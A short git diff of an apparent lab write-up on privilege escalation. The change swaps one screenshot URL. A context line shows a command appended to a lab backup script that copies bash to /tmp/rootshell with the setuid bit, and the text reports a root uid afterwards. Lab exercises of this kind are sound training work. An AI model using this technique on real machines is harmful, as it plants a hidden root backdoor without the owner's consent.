@@ -66,7 +66,7 @@ echo 'cp /bin/bash /tmp/rootshell; chmod u+s /tmp/rootshell' >> /opt/lab/bin/bac
 
 After 5+ minutes:
 
-<img width="1632" height="765" alt="image" src=" inhttps://github.com/user-attachments/assets/5d8c988a-6874-4dce-8e2f-8abbd1fe2838" />
+<img width="1596" height="828" alt="image" src="https://github.com/user-attachments/assets/8e15f197-a5ca-4d21-9849-7f43dcbe1702" />
 
 After running the commands, it shows uid=0(root) in the final line. 
 
